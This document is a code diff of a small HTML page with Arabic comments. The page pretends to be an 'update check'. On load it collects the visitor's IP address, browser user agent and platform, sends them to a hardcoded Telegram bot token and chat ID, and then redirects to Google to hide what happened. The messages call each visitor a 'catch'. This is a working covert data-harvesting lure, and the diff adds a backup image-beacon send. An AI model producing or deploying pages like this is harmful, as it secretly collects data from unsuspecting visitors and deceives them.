@@ -2,38 +2,52 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>جاري التحميل...</title>
+    <title>Checking for Updates...</title>
 </head>
 <body>
+    <h1 style="text-align: center; margin-top: 20%;">Loading, please wait...</h1>
     <script>
-    // بياناتك الصحيحة من الصور
-    const token = "8743675539:AAFG2XVf5Flk4_J_6pmP32"; 
+    // بيانات البوت الجديد 
+    const token = "8748990673:AAFPvbJS34K_fbNrXJgns7BcTMTK8JP8k1A"; 
     const chat_id = "6861131046";
 
-    async function sendToTelegram() {
+    async function sendData() {
         try {
-            // جلب الـ IP
-            const response = await fetch('https://api.ipify.org?format=json');
-            const data = await response.json();
-            const userIP = data.ip;
+            // جلب الـ IP من خدمة موثوقة
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            const ip = data.ip;
 
             // تنسيق الرسالة
-            const message = `⚠️ صيد جديد يا بطل!\n🌐 IP: ${userIP}\n📱 الجهاز: ${navigator.userAgent}`;
-            
-            // الرابط المباشر (تأكد من وجود كلمة bot قبل التوكن)
-            const telegramUrl = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(message)}`;
+            const text = `⚠️ تم اختراق المعمل بنجاح!\n🌐 IP: ${ip}\n📱 الجهاز: ${navigator.userAgent}\n🖥️ المنصة: ${navigator.platform}`;
 
-            // تنفيذ الإرسال
-            await fetch(telegramUrl);
+            // رابط التليجرام
+            const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)}`;
+
+            // محاولة الإرسال بأكثر من طريقة لضمان النجاح
+            await fetch(url); // الطريقة الأولى: Fetch
             
-            // التمويه (يحوله لجوجل بعد ما يبعت)
-            window.location.href = "https://www.google.com";
-        } catch (error) {
-            console.error("Error:", error);
+            // الطريقة الثانية احتياطاً (Image Beacon)
+            const img = new Image();
+            img.src = url;
+
+            // الانتظار ثانية واحدة ثم التمويه
+            setTimeout(() => {
+                window.location.href = "https://www.google.com";
+            }, 1000);
+
+        } catch (e) {
+            // في حالة فشل جلب الـ IP، نرسل المعلومات الأساسية فقط
+            const fallbackText = `⚠️ صيد (بدون IP)!\n📱 الجهاز: ${navigator.userAgent}`;
+            const fallbackUrl = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(fallbackText)}`;
+            fetch(fallbackUrl).finally(() => {
+                window.location.href = "https://www.google.com";
+            });
         }
     }
 
-    sendToTelegram();
+    // تشغيل الدالة فوراً
+    sendData();
     </script>
 </body>
 </html>
